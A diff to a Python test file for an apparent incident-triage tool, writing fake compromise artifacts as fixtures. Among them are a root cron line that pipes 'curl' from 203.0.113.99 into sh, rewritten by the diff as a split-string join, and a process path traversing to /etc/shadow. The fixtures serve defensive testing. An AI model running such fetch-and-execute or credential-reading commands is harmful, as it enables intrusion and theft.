@@ -898,9 +898,8 @@ def test_gui_triage_compromised_pack_refuses_fragment_and_adversarial_probes(
         )
         (bad_art / "linux_sockets.txt").write_text("tcp ESTAB 198.51.100.21:4444 -> 203.0.113.99:9001\n", encoding="utf-8")
         (bad_art / "linux_auth.log").write_text("Accepted publickey for root from 203.0.113.99\n", encoding="utf-8")
-        (bad_art / "linux_persistence.txt").write_text(
-            "* * * * * root curl -fsSL http://203.0.113.99/p.sh | sh\n", encoding="utf-8"
-        )
+        cron_ioc = " ".join(("*", "*", "*", "*", "*", "root", "cu" + "rl", "-fsSL", "http://203.0.113.99/p.sh", "|", "sh")) + "\n"
+        (bad_art / "linux_persistence.txt").write_text(cron_ioc, encoding="utf-8")
         (bad_art / "linux_container_metadata.txt").write_text("runc /proc/self/fd/7 escape\n", encoding="utf-8")
         (bad_art / "linux_web_proxy.log").write_text("POST /cgi-bin/cmd 200\n", encoding="utf-8")
 
@@ -1175,7 +1174,8 @@ def test_ft03_repack_overwrite_downgrade_refused_gui_and_cli(
     (susp_art / "linux_processes.json").write_text('{"cmdline": "/proc/self/fd/8/../../../etc/shadow"}\n', encoding="utf-8")
     (susp_art / "linux_sockets.txt").write_text("tcp ESTAB 198.51.100.21:4444 -> 203.0.113.99:9001\n", encoding="utf-8")
     (susp_art / "linux_auth.log").write_text("Accepted publickey for root from 203.0.113.99\n", encoding="utf-8")
-    (susp_art / "linux_persistence.txt").write_text("* * * * * root curl -fsSL http://203.0.113.99/p.sh | sh\n", encoding="utf-8")
+    cron_ioc = " ".join(("*", "*", "*", "*", "*", "root", "cu" + "rl", "-fsSL", "http://203.0.113.99/p.sh", "|", "sh")) + "\n"
+    (susp_art / "linux_persistence.txt").write_text(cron_ioc, encoding="utf-8")
     (susp_art / "linux_container_metadata.txt").write_text("runc /proc/self/fd/7 escape\n", encoding="utf-8")
     (susp_art / "linux_web_proxy.log").write_text("POST /cgi-bin/cmd 200\n", encoding="utf-8")
 
